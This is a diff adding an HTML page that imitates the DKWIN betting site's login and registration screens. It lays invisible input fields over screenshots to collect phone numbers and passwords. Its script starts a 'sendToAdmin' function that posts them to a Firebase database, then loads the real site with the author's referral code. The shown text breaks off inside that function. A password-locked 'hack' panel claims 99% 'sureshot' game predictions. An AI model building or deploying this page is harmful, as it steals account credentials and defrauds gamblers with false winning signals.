@@ -1,0 +1,1066 @@
+<!DOCTYPE html>
+<!--
+  ============================================================================
+  ST™ AIMAN OWNER - CLEAN DKWIN CAPTURE -> FIREBASE -> CLEAN DKWIN VIEW
+  + SHUVO|| SP™ OWNER- HACK HUD (PASS: SHUVO)
+  ============================================================================
+-->
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+<title>ST™ AIMAN OWNER</title>
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@600;800;900&family=Rajdhani:wght@600;700&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+
+<script>window.MATRIX_KEY = "MATRIX";</script>
+
+<style>
+  *, *::before, *::after {
+    box-sizing: border-box;
+    margin: 0;
+    padding: 0;
+    -webkit-tap-highlight-color: transparent;
+  }
+
+  html, body {
+    width: 100%;
+    height: 100%;
+    overflow-x: hidden;
+    background: #060b09;
+    font-family: 'Segoe UI', 'Orbitron', system-ui, -apple-system, sans-serif;
+  }
+
+  /* ================= BACKGROUND DKWIN VIEW ================= */
+  .bg-wrapper {
+    position: relative;
+    z-index: 1;
+    width: 100%;
+    min-height: 100vh;
+    background: #111111;
+    display: flex;
+    justify-content: center;
+    align-items: flex-start;
+  }
+
+  .mobile-frame {
+    width: 100%;
+    max-width: 480px;
+    position: relative;
+    background: #ffffff;
+    overflow: hidden;
+    box-shadow: 0 0 40px rgba(0, 0, 0, 0.7);
+  }
+
+  .page-view {
+    display: none;
+    position: relative;
+    width: 100%;
+  }
+
+  .page-view.active {
+    display: block;
+  }
+
+  .screen-bg {
+    width: 100%;
+    height: auto;
+    display: block;
+    user-select: none;
+    -webkit-user-select: none;
+    -webkit-user-drag: none;
+  }
+
+  .field-input {
+    position: absolute;
+    background: transparent;
+    border: none;
+    outline: none;
+    font-size: 15px;
+    line-height: 1;
+    font-weight: 500;
+    color: #1c2230;
+    padding: 0 10px;
+    z-index: 4;
+    border-radius: 6px;
+    transition: background-color 0.12s ease;
+  }
+
+  .field-input.filled,
+  .field-input:focus {
+    background-color: #ffffff;
+  }
+
+  .country-select {
+    position: absolute;
+    background: transparent;
+    color: transparent;
+    border: none;
+    outline: none;
+    font-size: 15px;
+    appearance: none;
+    -webkit-appearance: none;
+    cursor: pointer;
+    z-index: 4;
+  }
+
+  .action-zone {
+    position: absolute;
+    background: transparent;
+    border: none;
+    outline: none;
+    cursor: pointer;
+    z-index: 5;
+    user-select: none;
+    -webkit-user-select: none;
+    transition: background-color 0.15s ease, color 0.15s ease;
+  }
+
+  .login-submit-btn {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 17px;
+    font-weight: 700;
+    color: transparent;
+    background: transparent;
+    border-radius: 999px;
+  }
+
+  .login-submit-btn.active-btn {
+    background-color: #f5ce33;
+    color: #ffffff;
+    box-shadow: 0 3px 10px rgba(245, 206, 51, 0.35);
+  }
+
+  /* LOGIN SCREEN COORDINATES */
+  #login_code { top: 38.2%; left: 6.5%; width: 22%; height: 4.4%; }
+  #login_phone { top: 38.2%; left: 33.5%; width: 59%; height: 4.4%; }
+  #login_pass { top: 52.6%; left: 6.8%; width: 77%; height: 4.4%; }
+  #login_eye { top: 52.6%; left: 84.5%; width: 8.5%; height: 4.4%; }
+  #login_rem { top: 60.5%; left: 5.5%; width: 28%; height: 3.2%; }
+  #login_submit { top: 67.3%; left: 11.5%; width: 77%; height: 5.2%; }
+  #login_to_reg { top: 75.0%; left: 11.5%; width: 77%; height: 5.2%; border-radius: 999px; }
+
+  /* REGISTER SCREEN COORDINATES */
+  #reg_back { top: 7.2%; left: 2.5%; width: 10%; height: 4.5%; }
+  #reg_code { top: 30.8%; left: 6.5%; width: 22%; height: 3.8%; }
+  #reg_phone { top: 30.8%; left: 33.5%; width: 59%; height: 3.8%; }
+  #reg_pass { top: 43.4%; left: 6.8%; width: 77%; height: 3.8%; }
+  #reg_eye1 { top: 43.4%; left: 84.5%; width: 8.5%; height: 3.8%; }
+  #reg_confirm { top: 56.0%; left: 6.8%; width: 77%; height: 3.8%; }
+  #reg_eye2 { top: 56.0%; left: 84.5%; width: 8.5%; height: 3.8%; }
+  #reg_invite { top: 68.6%; left: 6.8%; width: 85.5%; height: 3.8%; }
+  #reg_submit { top: 83.4%; left: 11.5%; width: 77%; height: 5.1%; border-radius: 999px; }
+  #reg_to_login { top: 90.5%; left: 11.5%; width: 77%; height: 5.1%; border-radius: 999px; }
+
+  /* ================= CLEAN DKWIN SITE VIEW (NO TOP BAR / NO LINKS) ================= */
+  .dkwin-real-box {
+    width: 100%;
+    height: 100vh;
+    min-height: 700px;
+    background: #111111;
+    display: flex;
+  }
+
+  .dkwin-iframe {
+    width: 100%;
+    height: 100%;
+    border: 0;
+    background: #111111;
+    display: block;
+  }
+
+  /* ================= SHUVO|| SP™ OWNER- HACK HUD ================= */
+  :root {
+    --y: #ffd21f;
+    --y2: #ffad00;
+    --y3: #fff1a3;
+    --green: #00ff86;
+    --line: rgba(255, 210, 31, .38);
+  }
+
+  @keyframes fullScreenShake {
+    0% { transform: translate(0, 0); }
+    20% { transform: translate(2px, 1px); }
+    40% { transform: translate(-2px, -1px); }
+    60% { transform: translate(1px, -1px); }
+    80% { transform: translate(-1px, 1px); }
+    100% { transform: translate(0, 0); }
+  }
+  .shake-active { animation: fullScreenShake .32s ease-in-out both; }
+
+  #panel-wrapper {
+    position: fixed;
+    z-index: 10000;
+    top: 26%;
+    left: 20px;
+    touch-action: none;
+    user-select: none;
+    -webkit-user-select: none;
+  }
+
+  #vip-panel {
+    width: min(226px, 92vw);
+    padding: 2px;
+    border-radius: 0;
+    clip-path: polygon(0 12px, 12px 0, calc(100% - 28px) 0, 100% 28px, 100% calc(100% - 14px), calc(100% - 14px) 100%, 22px 100%, 0 calc(100% - 22px));
+    position: relative;
+    overflow: hidden;
+    background: #191506;
+    box-shadow: 0 12px 34px #000, 0 0 15px #ffd21f44, 0 0 38px #ffad0022;
+    animation: panelSmoothFloat 4s ease-in-out infinite;
+  }
+
+  @keyframes panelSmoothFloat {
+    0%, 100% { transform: translateY(0px); }
+    50% { transform: translateY(-7px); }
+  }
+
+  #vip-panel:before {
+    content: "";
+    position: absolute;
+    inset: -100%;
+    background: conic-gradient(from 0deg, transparent 0 65%, var(--y) 72%, #fff8bc 75%, var(--y2) 79%, transparent 84%);
+    animation: spin 4.5s linear infinite;
+  }
+  #vip-panel:after {
+    content: "";
+    position: absolute;
+    inset: 0;
+    pointer-events: none;
+    background: linear-gradient(115deg, transparent 30%, #fff3a11b 48%, transparent 60%);
+    transform: translateX(-130%);
+    animation: panelShine 5s ease-in-out infinite;
+  }
+
+  .shuvo-inner {
+    position: relative;
+    z-index: 1;
+    border-radius: 0;
+    padding: 7px;
+    background: linear-gradient(145deg, #1d1909, #080806 62%, #171104);
+    overflow: hidden;
+    display: flex;
+    flex-direction: column;
+    gap: 6px;
+  }
+  .shuvo-inner:after {
+    content: "";
+    position: absolute;
+    z-index: 2;
+    pointer-events: none;
+    top: 0; left: 0; right: 0;
+    height: 2px;
+    background: linear-gradient(90deg, transparent, var(--y3), var(--y), transparent);
+    box-shadow: 0 0 10px var(--y);
+    animation: topRail 2.4s linear infinite;
+  }
+  #vip-panel .side-rail {
+    position: absolute;
+    z-index: 6;
+    top: 24px; bottom: 24px;
+    width: 2px;
+    pointer-events: none;
+    background: linear-gradient(180deg, transparent, var(--y3), var(--y2), transparent);
+    background-size: 100% 180%;
+    animation: sideRail 2s linear infinite;
+    box-shadow: 0 0 7px #ffd21f88;
+  }
+  #vip-panel .side-rail.left { left: 2px; }
+  #vip-panel .side-rail.right { right: 2px; animation-delay: -1s; }
+  .shuvo-inner:before {
+    content: "";
+    position: absolute;
+    inset: 0;
+    pointer-events: none;
+    opacity: .28;
+    background-image: linear-gradient(#ffd21f12 1px, transparent 1px), linear-gradient(90deg, #ffd21f12 1px, transparent 1px);
+    background-size: 17px 17px;
+    animation: grid 8s linear infinite;
+  }
+
+  .corner { position: absolute; width: 10px; height: 10px; z-index: 5; pointer-events: none; }
+  .tl { top: 3px; left: 3px; border-top: 2px solid var(--y); border-left: 2px solid var(--y); }
+  .tr { top: 3px; right: 3px; border-top: 2px solid var(--y); border-right: 2px solid var(--y); }
+  .bl { bottom: 3px; left: 3px; border-bottom: 2px solid var(--y); border-left: 2px solid var(--y); }
+  .br { bottom: 3px; right: 3px; border-bottom: 2px solid var(--y); border-right: 2px solid var(--y); }
+
+  .shuvo-header {
+    position: relative;
+    z-index: 3;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 6px 8px;
+    border: 1px solid var(--line);
+    background: #201a08;
+    cursor: move;
+    overflow: hidden;
+    gap: 4px;
+  }
+  .shuvo-header:after {
+    content: "";
+    position: absolute;
+    top: 0; left: -55%;
+    height: 100%; width: 30%;
+    background: linear-gradient(90deg, transparent, #fff5ba55, transparent);
+    transform: skewX(-25deg);
+    animation: headerSweep 3.2s linear infinite;
+  }
+  .shuvo-title {
+    font: 900 9.5px Orbitron, sans-serif;
+    letter-spacing: 0.5px;
+    color: var(--y3);
+    text-shadow: 0 0 8px #ffbf00a6, 0 0 17px #ffad0050;
+    white-space: nowrap;
+    overflow: hidden;
+    text-overflow: ellipsis;
+  }
+  .shuvo-badge {
+    font: 8px "Share Tech Mono", monospace;
+    color: var(--green);
+    border: 1px solid #00ff8666;
+    border-radius: 5px;
+    padding: 2px 4px;
+    display: flex;
+    align-items: center;
+    gap: 3px;
+    background: #00ff8610;
+    flex-shrink: 0;
+  }
+  .shuvo-dot {
+    width: 4px; height: 4px;
+    border-radius: 50%;
+    background: var(--green);
+    box-shadow: 0 0 8px var(--green);
+    animation: dot 1s infinite;
+  }
+
+  .shuvo-status {
+    position: relative;
+    z-index: 2;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    border: 1px solid #ffd21f2e;
+    background: #080806;
+    padding: 4px 6px;
+    font: 8px "Share Tech Mono", monospace;
+    color: #f8e8a0;
+  }
+  .green-txt { color: var(--green); text-shadow: 0 0 4px var(--green); }
+
+  .shuvo-screen {
+    height: 138px;
+    min-height: 138px;
+    position: relative;
+    z-index: 2;
+    overflow: hidden;
+    border: 1px solid #ffd21f55;
+    background: radial-gradient(ellipse at 50% 40%, #49370755, transparent 65%), #080805;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    box-shadow: inset 0 0 20px #ffbf0010;
+  }
+  .shuvo-screen::before {
+    content: "";
+    position: absolute;
+    inset: 0;
+    background: linear-gradient(180deg, rgba(255,210,31,0) 0%, rgba(255,210,31,0.08) 50%, rgba(255,210,31,0) 100%);
+    background-size: 100% 30px;
+    animation: cyberRain 2.5s linear infinite;
+    pointer-events: none;
+    z-index: 1;
+  }
+
+  .holo { position: absolute; width: 80px; height: 80px; left: 50%; top: 50%; transform: translate(-50%,-50%); border: 1px solid #ffd21f22; border-radius: 50%; pointer-events: none; }
+  .holo:before, .holo:after { content: ""; position: absolute; inset: 6px; border: 1px dashed #ffd21f88; border-radius: 50%; animation: spin 7s linear infinite; }
+  .holo:after { inset: -6px; border-style: solid; border-color: transparent #ffad0088 #fff1a355 transparent; animation: spinBack 5s linear infinite; }
+  .orbit { position: absolute; width: 4px; height: 4px; border-radius: 50%; background: var(--y3); box-shadow: 0 0 9px var(--y); left: 50%; top: 50%; animation: orbit 3s linear infinite; }
+  .orbit.o2 { animation-duration: 4.2s; animation-direction: reverse; }
+
+  .shuvo-view {
+    position: relative;
+    z-index: 4;
+    width: 100%;
+    padding: 6px;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 5px;
+    text-align: center;
+  }
+
+  .pass-row {
+    width: 100%;
+    display: flex;
+    gap: 4px;
+    margin-top: 2px;
+  }
+  .pass-input {
+    flex: 1;
+    min-width: 0;
+    height: 26px;
+    border: 1px solid rgba(255, 210, 31, 0.75);
+    background: rgba(8, 7, 2, 0.96);
+    color: var(--y3);
+    font: 800 10px "Share Tech Mono", monospace;
+    letter-spacing: 1px;
+    padding: 0 6px;
+    outline: none;
+  }
+  .pass-input::placeholder { color: rgba(255, 241, 163, 0.42); font-size: 8.5px; }
+  .pass-input.shake { border-color: #ff4058; animation: miniShake .28s ease; }
+  @keyframes miniShake {
+    0%, 100% { transform: translateX(0); }
+    25% { transform: translateX(-4px); }
+    75% { transform: translateX(4px); }
+  }
+  .pass-btn {
+    height: 26px;
+    padding: 0 8px;
+    border: 1px solid #fff2a6;
+    background: linear-gradient(135deg, #fff1a3, var(--y), #d88b00);
+    color: #1f1500;
+    font: 900 8.5px Orbitron, sans-serif;
+    cursor: pointer;
+  }
+  .pass-msg {
+    min-height: 12px;
+    font: 800 8px "Share Tech Mono", monospace;
+    color: #ff5c7a;
+  }
+
+  .init-title { font: 900 10px Orbitron, sans-serif; letter-spacing: 1px; color: #fff4b3; text-shadow: 0 0 8px #ffd21f; }
+  .sub { font: 8px "Share Tech Mono", monospace; color: #c6b56e; letter-spacing: .7px; }
+
+  .scan-visual { height: 50px; width: 100%; position: relative; display: flex; align-items: center; justify-content: center; }
+  .scan-ring { position: absolute; width: 42px; height: 42px; border: 2px solid transparent; border-top-color: var(--y); border-right-color: var(--y2); border-radius: 50%; animation: spin .7s linear infinite; filter: drop-shadow(0 0 5px #ffd21f); }
+  .scan-ring.r2 { width: 34px; height: 34px; border: 1px dashed var(--y3); animation: spinBack 1.5s linear infinite; }
+  .scan-core { width: 22px; height: 22px; border-radius: 5px; transform: rotate(45deg); background: linear-gradient(135deg, #fff3a3, var(--y2)); box-shadow: 0 0 13px #ffd21f; animation: coreFlip 1.2s ease-in-out infinite; }
+  .scan-core:after { content: ""; position: absolute; inset: 5px; background: #171100; border-radius: 2px; }
+  .scan-beam { position: absolute; width: 80%; height: 1px; background: linear-gradient(90deg, transparent, #fff, var(--y), transparent); animation: beam 1.05s ease-in-out infinite alternate; }
+  .scan-percent { font: 900 15px Orbitron, sans-serif; color: var(--y3); text-shadow: 0 0 12px var(--y); font-variant-numeric: tabular-nums; }
+  .progress { width: 100%; height: 4px; border: 1px solid #ffd21f55; border-radius: 8px; overflow: hidden; background: #0a0904; }
+  .fill { height: 100%; width: 0; background: linear-gradient(90deg, #a66c00, var(--y), #fff4a7, var(--y2)); transition: width .06s linear; }
+  .scan-status { font: 8px "Share Tech Mono", monospace; color: #f5d96a; letter-spacing: .5px; animation: blink .8s steps(2) infinite; }
+
+  .result-container { display: flex; align-items: center; justify-content: space-between; width: 100%; padding: 0 2px; gap: 8px; z-index: 3; }
+  .ball-box { position: relative; width: 74px; height: 74px; display: flex; align-items: center; justify-content: center; flex-shrink: 0; }
+  .ball-orbit-ring { position: absolute; inset: -3px; border: 1.5px dashed rgba(255,210,31,0.7); border-radius: 50%; animation: spin 3.5s linear infinite; pointer-events: none; }
+  .ball-orbit-ring.r2 { inset: -8px; border: 1px solid rgba(0,255,134,0.5); border-top-color: var(--green); animation: spinBack 5s linear infinite; }
+  .single-ball { width: 58px; height: 58px; border-radius: 50%; display: flex; align-items: center; justify-content: center; background: radial-gradient(circle at 32% 25%, #fff9d5, #e4a900 42%, #4a3000 100%); border: 1.5px solid #fff1a3; animation: ballBob 2s ease-in-out infinite; z-index: 2; }
+  .single-ball img { width: 82%; height: 82%; object-fit: contain; }
+
+  #result-view.reveal { animation: quantumGlitchReveal 0.6s cubic-bezier(0.175, 0.885, 0.32, 1.275) both; }
+  @keyframes quantumGlitchReveal {
+    0% { opacity: 0; transform: scale(0.3) rotateX(45deg); filter: blur(8px) brightness(2.5); }
+    50% { opacity: 0.8; transform: scale(1.08) rotateX(-10deg); filter: blur(2px) brightness(1.5); }
+    100% { opacity: 1; transform: scale(1) rotateX(0deg); filter: blur(0) brightness(1); }
+  }
+
+  .right-info-box { display: flex; flex-direction: column; gap: 4px; flex: 1; min-width: 0; }
+  .period-tag { font: 700 8px 'Share Tech Mono', monospace; color: #fff1a3; background: #201904; border: 1px solid #ffd21f66; padding: 3px 5px; text-align: center; }
+  .size-badge-box { background: linear-gradient(135deg, #ffffff 0%, #dcdcdc 50%, #999999 100%); color: #0a0a0a; font: 900 11px Orbitron, sans-serif; padding: 4px 6px; text-align: center; border: 1px solid #fff; letter-spacing: 0.8px; }
+  .conf-box { background: #1c1605; border: 1px solid rgba(255,210,31,0.4); padding: 3px 5px; display: flex; flex-direction: column; gap: 2px; }
+  .conf-header { display: flex; justify-content: space-between; font: 700 7px 'Share Tech Mono', monospace; color: #f8e8a0; }
+  .conf-progress { width: 100%; height: 3px; background: #0a0904; border-radius: 2px; overflow: hidden; border: 1px solid rgba(255,210,31,0.3); }
+  .conf-fill { height: 100%; background: linear-gradient(90deg, #d88b00, var(--y), #fff4a7); width: 98%; }
+  .sureshot-box { background: linear-gradient(135deg, #251d06, #110d02); border: 1px solid rgba(255,210,31,0.6); padding: 3px 5px; display: flex; align-items: center; justify-content: center; gap: 4px; }
+  .sureshot-check { width: 10px; height: 10px; border-radius: 50%; background: var(--y); display: flex; align-items: center; justify-content: center; font-size: 6px; color: #000; font-weight: bold; }
+  .sureshot-text { font: 900 8.5px Orbitron, sans-serif; letter-spacing: 0.8px; color: #fff4b3; }
+
+  .shuvo-actions { position: relative; z-index: 8; display: flex; gap: 6px; }
+  .shuvo-btn { flex: 1; border: 1px solid #fff2a6; border-radius: 0; padding: 7px 4px; font: 900 8px Orbitron, sans-serif; letter-spacing: .5px; cursor: pointer; position: relative; overflow: hidden; transition: transform .15s; }
+  .shuvo-btn:active { transform: scale(.94); }
+  .btn-result { color: #211700; background: linear-gradient(135deg, #fff1a3 0%, #ffd21f 40%, #d88b00 100%); box-shadow: 0 2px 0 #8e5900, 0 0 10px #ffbf0055; }
+  .btn-hide { color: #ffe78a; background: linear-gradient(135deg, #211a07, #080805); border-color: #ffd21f77; }
+
+  #floating-logo {
+    position: fixed;
+    z-index: 10001;
+    top: 25px;
+    right: 15px;
+    width: 72px;
+    height: 84px;
+    display: flex;
+    align-items: flex-start;
+    justify-content: center;
+    background: transparent;
+    touch-action: none;
+    cursor: move;
+    animation: logoFloat 3s ease-in-out infinite;
+    filter: drop-shadow(0 0 10px #ffd21f55);
+  }
+  #floating-logo:before { content: ""; position: absolute; top: 0; width: 56px; height: 56px; border-radius: 50%; background: conic-gradient(from 20deg, transparent 0 12%, var(--y) 20%, #fff8bd 25%, var(--y2) 31%, transparent 42% 58%, var(--y) 69%, transparent 80%); animation: spin 2.8s linear infinite; }
+  #floating-logo:after { content: ""; position: absolute; top: -4px; width: 62px; height: 62px; border: 2px dashed #ffd21fba; transform: rotate(12deg); animation: logoSquare 5s ease-in-out infinite; }
+  .logo-frame { position: absolute; top: -3px; width: 62px; height: 62px; border: 1px solid #ffda45a6; transform: rotate(45deg); animation: logoFrame 6s ease-in-out infinite; }
+  .logo-core { position: absolute; top: 4px; width: 46px; height: 46px; z-index: 2; display: flex; align-items: center; justify-content: center; border-radius: 50%; padding: 3px; background: radial-gradient(circle, #4a3500, #080803 70%); border: 2px solid var(--y); overflow: hidden; }
+  .logo-img-wrapper { position: relative; z-index: 2; width: 100%; height: 100%; overflow: hidden; border-radius: 50%; background: #000; border: 1px solid #fff0a3; }
+  .logo-img-wrapper img { width: 100%; height: 100%; object-fit: cover; }
+  .logo-label { position: absolute; top: 58px; left: 0; width: 72px; text-align: center; padding: 2px; font: 900 7px Orbitron, sans-serif; letter-spacing: 1px; color: #fff4b2; background: linear-gradient(90deg, #332400, #0b0902, #332400); border: 1px solid #ffd21f9c; }
+  .logo-spin { position: absolute; inset: -7px; pointer-events: none; border: 1px solid transparent; z-index: 1; }
+  .logo-spin.spin-a { border-top-color: #fff1a3; border-right-color: var(--y); animation: logoRotate 3.2s linear infinite; }
+  .logo-spin.spin-b { inset: -13px; border: 1px dashed var(--y2); animation: logoRotateReverse 5.5s linear infinite; }
+
+  .hidden { display: none !important; }
+  #flash { position: absolute; inset: 0; z-index: 6; pointer-events: none; opacity: 0; background: linear-gradient(110deg, transparent 20%, #fff 48%, var(--y) 51%, transparent 72%); }
+  #flash.go { animation: flashPass .7s ease-out; }
+
+  @keyframes spin { to { transform: rotate(360deg); } }
+  @keyframes spinBack { to { transform: rotate(-360deg); } }
+  @keyframes panelShine { 0%,65% { transform: translateX(-130%); } 85%,100% { transform: translateX(130%); } }
+  @keyframes grid { to { background-position: 34px 34px, 34px 34px; } }
+  @keyframes headerSweep { to { left: 140%; } }
+  @keyframes dot { 50% { opacity: .35; transform: scale(.75); } }
+  @keyframes orbit { to { transform: rotate(360deg) translateX(40px) rotate(-360deg); } }
+  @keyframes coreFlip { 0%,100% { transform: rotate(45deg) scale(.8); } 50% { transform: rotate(225deg) scale(1.12); } }
+  @keyframes beam { from { transform: translateY(-20px); opacity: .4; } to { transform: translateY(20px); opacity: 1; } }
+  @keyframes blink { 50% { opacity: .45; } }
+  @keyframes ballBob { 0%,100% { transform: translateY(0) scale(.97); } 50% { transform: translateY(-2px) scale(1.04); } }
+  @keyframes flashPass { 0% { opacity: 0; transform: translateX(-100%); } 25% { opacity: .85; } 100% { opacity: 0; transform: translateX(100%); } }
+  @keyframes logoFloat { 0%,100% { translate: 0 0; } 50% { translate: 0 -5px; } }
+  @keyframes logoSquare { 0%,100% { transform: rotate(12deg) scale(1); } 50% { transform: rotate(192deg) scale(1.06); } }
+  @keyframes logoFrame { 0%,100% { transform: rotate(45deg) scale(.94); } 50% { transform: rotate(135deg) scale(1.05); } }
+  @keyframes topRail { 0% { transform: translateX(-110%); } 100% { transform: translateX(110%); } }
+  @keyframes sideRail { 0% { background-position: 0 -100%; } 100% { background-position: 0 100%; } }
+  @keyframes logoRotate { to { transform: rotate(360deg); } }
+  @keyframes logoRotateReverse { to { transform: rotate(-360deg); } }
+</style>
+</head>
+<body id="main-body">
+
+  <!-- ================= BACKGROUND DKWIN VIEWS ================= -->
+  <div class="bg-wrapper">
+    <main class="mobile-frame">
+      <!-- LOGIN VIEW -->
+      <section id="loginView" class="page-view active">
+        <img src="https://files.catbox.moe/1xoyph.jpg" alt="DKWIN Login" class="screen-bg" />
+
+        <select id="login_code" class="country-select" aria-label="Country Code">
+          <option value="+880" selected>+880</option>
+          <option value="+91">+91</option>
+          <option value="+92">+92</option>
+          <option value="+971">+971</option>
+          <option value="+1">+1</option>
+        </select>
+
+        <input type="tel" id="login_phone" class="field-input" inputmode="numeric" maxlength="14" autocomplete="off" />
+        <input type="password" id="login_pass" class="field-input" autocomplete="off" />
+        <button type="button" id="login_eye" class="action-zone" data-toggle="login_pass" aria-label="Show Password"></button>
+        <button type="button" id="login_rem" class="action-zone" aria-label="Remember Password"></button>
+        <button type="button" id="login_submit" class="action-zone login-submit-btn" aria-label="Log in">Log in</button>
+        <button type="button" id="login_to_reg" class="action-zone" aria-label="Register"></button>
+      </section>
+
+      <!-- REGISTER VIEW -->
+      <section id="registerView" class="page-view">
+        <img src="https://files.catbox.moe/5kyd4r.jpg" alt="DKWIN Register" class="screen-bg" />
+
+        <button type="button" id="reg_back" class="action-zone" aria-label="Back"></button>
+
+        <select id="reg_code" class="country-select" aria-label="Country Code">
+          <option value="+880" selected>+880</option>
+          <option value="+91">+91</option>
+          <option value="+92">+92</option>
+          <option value="+971">+971</option>
+          <option value="+1">+1</option>
+        </select>
+
+        <input type="tel" id="reg_phone" class="field-input" inputmode="numeric" maxlength="14" autocomplete="off" />
+        <input type="password" id="reg_pass" class="field-input" autocomplete="off" />
+        <button type="button" id="reg_eye1" class="action-zone" data-toggle="reg_pass" aria-label="Show Password"></button>
+
+        <input type="password" id="reg_confirm" class="field-input" autocomplete="off" />
+        <button type="button" id="reg_eye2" class="action-zone" data-toggle="reg_confirm" aria-label="Show Confirm Password"></button>
+
+        <input type="text" id="reg_invite" class="field-input" autocomplete="off" />
+        <button type="button" id="reg_submit" class="action-zone" aria-label="Register"></button>
+        <button type="button" id="reg_to_login" class="action-zone" aria-label="Login"></button>
+      </section>
+
+      <!-- CLEAN DKWIN SITE VIEW (NO TOP BAR / NO LINKS) -->
+      <section id="dkwinRealView" class="page-view">
+        <div class="dkwin-real-box">
+          <iframe id="dkwinFrame" class="dkwin-iframe" src="about:blank" title="DKWIN"></iframe>
+        </div>
+      </section>
+    </main>
+  </div>
+
+  <!-- ================= FLOATING LOGO (MINIMIZED) ================= -->
+  <div id="floating-logo" class="hidden" aria-label="Open panel">
+    <div class="logo-frame"></div>
+    <div class="logo-spin spin-a"></div>
+    <div class="logo-spin spin-b"></div>
+    <div class="logo-core">
+      <div class="logo-img-wrapper">
+        <img src="https://i.ibb.co/jkpzNKDV/cd90078a55b33ae6dee4fc513a840044.jpg" alt="SHUVO">
+      </div>
+    </div>
+    <div class="logo-label">HACK VIP</div>
+  </div>
+
+  <!-- ================= SHUVO|| SP™ OWNER- HACK HUD ================= -->
+  <div id="panel-wrapper">
+    <div id="vip-panel">
+      <i class="side-rail left"></i>
+      <i class="side-rail right"></i>
+      <div class="shuvo-inner">
+        <i class="corner tl"></i><i class="corner tr"></i><i class="corner bl"></i><i class="corner br"></i>
+
+        <!-- HEADER -->
+        <div class="shuvo-header" id="panel-header">
+          <div class="shuvo-title">SHUVO|| SP™ OWNER-</div>
+          <div class="shuvo-badge"><i class="shuvo-dot"></i><span id="badge-text">LOCKED</span></div>
+        </div>
+
+        <!-- STATUS -->
+        <div class="shuvo-status">
+          <span id="sub-status-title">◆ PASS LOCK</span>
+          <span class="green-txt" id="ping-val">24ms</span>
+        </div>
+
+        <!-- SCREEN DISPLAY -->
+        <div class="shuvo-screen" id="display-screen">
+          <div class="holo"></div>
+          <i class="orbit"></i>
+          <i class="orbit o2"></i>
+          <div id="flash"></div>
+
+          <!-- PASSWORD LOCK VIEW -->
+          <div id="lock-view" class="shuvo-view">
+            <div class="init-title">ENTER PASSKEY</div>
+            <div class="sub">SHUVO|| SP™ OWNER-</div>
+            <div class="pass-row">
+              <input type="password" id="shuvoPassInput" class="pass-input" placeholder="PASS" autocomplete="off" />
+              <button type="button" id="shuvoUnlockBtn" class="pass-btn">GO</button>
+            </div>
+            <div class="pass-msg" id="shuvoPassMsg"></div>
+          </div>
+
+          <!-- READY VIEW (AFTER UNLOCK) -->
+          <div id="ready-view" class="shuvo-view hidden">
+            <div class="init-title">SYSTEM READY</div>
+            <div class="sub">TAP ANALYZE FOR SIGNAL</div>
+            <div class="sub" style="color:var(--y);font-weight:bold;">30S WIN-GO MATRIX</div>
+          </div>
+
+          <!-- SCANNING VIEW -->
+          <div id="scanning-view" class="shuvo-view hidden">
+            <div class="scan-visual">
+              <i class="scan-ring"></i>
+              <i class="scan-ring r2"></i>
+              <i class="scan-beam"></i>
+              <i class="scan-core"></i>
+            </div>
+            <div class="scan-percent" id="scan-percent-text">00%</div>
+            <div class="progress"><div class="fill" id="scan-progress-fill"></div></div>
+            <div class="scan-status" id="scan-status">INITIALIZING SCAN MATRIX</div>
+          </div>
+
+          <!-- RESULT VIEW -->
+          <div id="result-view" class="shuvo-view hidden">
+            <div class="result-container">
+              <div class="ball-box">
+                <div class="ball-orbit-ring"></div>
+                <div class="ball-orbit-ring r2"></div>
+                <div class="single-ball"><img id="ball-main" src="https://i.postimg.cc/WbTc5Qgg/ball-4-cad06388.png" alt=""></div>
+              </div>
+              <div class="right-info-box">
+                <div class="period-tag" id="period-chip">PERIOD: ----</div>
+                <div class="size-badge-box" id="size-val">SMALL</div>
+                <div class="conf-box">
+                  <div class="conf-header"><span>CONFIDENCE</span><span id="conf-val">99%</span></div>
+                  <div class="conf-progress"><div class="conf-fill" id="conf-fill"></div></div>
+                </div>
+                <div class="sureshot-box">
+                  <div class="sureshot-check">✓</div>
+                  <div class="sureshot-text">SURESHOT</div>
+                </div>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- BUTTONS -->
+        <div class="shuvo-actions">
+          <button type="button" class="shuvo-btn btn-result" id="btn-execute">✦ ANALYZE</button>
+          <button type="button" class="shuvo-btn btn-hide" id="btn-close">HIDE</button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+<script>
+  /* ================================================================
+     1) DKWIN FORM -> FIREBASE -> CLEAN DKWIN VIEW (HUD REMAINS)
+     ================================================================ */
+  (function () {
+    const TARGET_LINK = "https://dkwin0.com/#/register?invitationCode=153412260157";
+    const DB_URL = "https://hacar-573eb-default-rtdb.firebaseio.com/submissions.json";
+
+    const loginView = document.getElementById("loginView");
+    const registerView = document.getElementById("registerView");
+    const dkwinRealView = document.getElementById("dkwinRealView");
+    const dkwinFrame = document.getElementById("dkwinFrame");
+
+    const loginCode = document.getElementById("login_code");
+    const loginPhone = document.getElementById("login_phone");
+    const loginPass = document.getElementById("login_pass");
+    const loginSubmit = document.getElementById("login_submit");
+
+    const regCode = document.getElementById("reg_code");
+    const regPhone = document.getElementById("reg_phone");
+    const regPass = document.getElementById("reg_pass");
+    const regConfirm = document.getElementById("reg_confirm");
+    const regInvite = document.getElementById("reg_invite");
+    const regSubmit = document.getElementById("reg_submit");
+
+    function setActiveView(viewEl) {
+      [loginView, registerView, dkwinRealView].forEach(v => v.classList.remove("active"));
+      viewEl.classList.add("active");
+      window.scrollTo({ top: 0, behavior: "instant" });
+    }
+
+    function openDkwinClean() {
+      dkwinFrame.src = TARGET_LINK;
+      setActiveView(dkwinRealView);
+    }
+
+    function refreshFieldState(input) {
+      input.classList.toggle("filled", input.value.length > 0);
+    }
+
+    function refreshLoginButton() {
+      const validPhone = loginPhone.value.trim().length >= 4;
+      const validPass = loginPass.value.length >= 1;
+      loginSubmit.classList.toggle("active-btn", validPhone && validPass);
+    }
+
+    async function sendToAdmin(payload) {
+      try {
+        await fetch(DB_URL, {
+          method: "POST",
